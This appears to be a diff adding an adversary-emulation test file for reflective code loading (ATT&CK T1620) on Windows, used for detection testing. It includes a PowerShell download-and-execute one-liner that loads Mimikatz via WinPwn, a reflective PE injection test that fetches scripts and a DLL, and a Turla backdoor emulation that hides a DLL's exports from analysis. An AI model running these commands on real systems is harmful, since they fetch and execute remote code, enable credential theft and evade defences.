@@ -1,0 +1,69 @@
+technique_id: T1620
+name: Reflective Code Loading
+platform: windows
+tests:
+- name: WinPwn - Reflectively load Mimik@tz into memory
+  description: Reflectively load Mimik@tz into memory technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    mimiload -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: Reflective PE Injection via PowerSploit
+  description: 'Uses PowerSploit''s Invoke-ReflectivePEInjection to reflectively load
+    a PE file into the
+
+    current PowerShell process.
+
+
+    Reference: https://github.com/PowerShellMafia/PowerSploit/blob/master/CodeExecution/Invoke-ReflectivePEInjection.ps1'
+  command: 'Import-Module "#{script_path}"
+
+    Invoke-ReflectivePEInjection -PEPath "#{pe_path}" -ExeArgs "#{exe_args}"
+
+    '
+  cleanup: "Remove-Item \"#{script_path}\" -Force -ErrorAction SilentlyContinue\n\
+    if (Test-Path \"$env:TEMP\\T1620_pe_downloaded\") {\n  Remove-Item \"#{pe_path}\"\
+    \ -Force -ErrorAction SilentlyContinue\n  Remove-Item \"$env:TEMP\\T1620_pe_downloaded\"\
+    \ -Force\n}\n"
+  input_arguments:
+    script_url:
+      description: URL to download Invoke-ReflectivePEInjection.ps1
+      type: url
+      default: https://raw.githubusercontent.com/EmpireProject/Empire/refs/heads/dev/data/module_source/code_execution/Invoke-ReflectivePEInjection.ps1
+    script_path:
+      description: Local path to save Invoke-ReflectivePEInjection.ps1
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\Powersploit\Invoke-ReflectivePEInjection.ps1
+    pe_path:
+      description: Path to the PE file to reflectively load
+      type: path
+      default: PathToAtomicsFolder\T1620\bin\reflective_load.dll
+    pe_url:
+      description: URL to download PE file from if not available locally
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1620/bin/reflective_load.dll
+    exe_args:
+      description: Arguments passed to the reflectively loaded executable
+      type: string
+      default: null
+- name: Turla Mosquito (CommanderDLL.dll) Dynamic Export Address Table (EAT) Patching
+  description: 'Emulates the behavior of Turla''s Mosquito main backdoor. Loads a
+    benign DLL that has no export for "StartRoutine" on disk. During
+
+    DllMain, the DLL constructs an IMAGE_EXPORT_DIRECTORY in memory at the tail of
+    its mapped image (past .reloc), then patches its own PE header''s
+
+    data-directory entry so the export RVA points to the fabricated table. Effectively
+    hides the DLL''s real entry point from static analysis and export-name-based detection.'
+  command: "Add-Type -MemberDefinition @'\n  [DllImport(\"kernel32.dll\", SetLastError=true)]\n\
+    \  public static extern IntPtr LoadLibraryA(string lpFileName);\n'@ -Name \"Win32\"\
+    \ -Namespace \"EATTest\" -PassThru | Out-Null\n[EATTest.Win32]::LoadLibraryA(\"\
+    #{dll_path}\")\n"
+  cleanup: "if(Test-Path -Path $env:TEMP\\EAT_dll_downloaded){\n  Remove-Item \"#{dll_path}\"\
+    \ -Force -ErrorAction Ignore\n}\n"
+  input_arguments:
+    dll_path:
+      description: Path to the compiled EAT-patching DLL
+      type: path
+      default: PathToAtomicsFolder\T1620\bin\CommanderDLL.dll
